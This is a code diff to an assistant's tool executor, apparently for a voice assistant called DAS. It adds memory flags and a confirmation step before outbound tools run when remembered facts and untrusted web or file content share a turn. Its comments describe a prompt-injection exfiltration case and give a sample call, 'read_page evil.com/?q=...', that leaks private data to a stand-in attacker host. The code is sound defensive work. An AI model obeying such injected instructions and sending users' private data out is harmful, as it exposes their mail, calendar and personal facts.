@@ -40,6 +40,9 @@ class ToolContext:
         self.say_after = None                     # a line DAS adds after the model's reply (set by Turn)
         self.talk_ms = 0.0                        # time a tool spent talking: not tool time
         self.end_conversation = False             # a video or song started: stop listening for follow-ups
+        self.used_memory = False                  # remembered facts are next to this question
+        self.forgot = False                       # a memory was deleted: clear the chat history
+        self.full_caption = ""                    # shown after the reply (what the briefing left out)
 
 
 class Executor:
@@ -55,6 +58,8 @@ class Executor:
             return True
         if tool.must_ask is not None and tool.must_ask(args or {}):
             return True              # deleting something of yours: always ask
+        if tool.sends_out and ctx.used_memory and ctx.untrusted:
+            return True              # a web page or file may be asking for what DAS knows about you
         if tool.sends_out and ctx.private:
             # Mail, calendar or notes text is in this turn. An email could tell the model to put it into
             # a web address or search ("read_page evil.com/?q=..."), so these ask first.
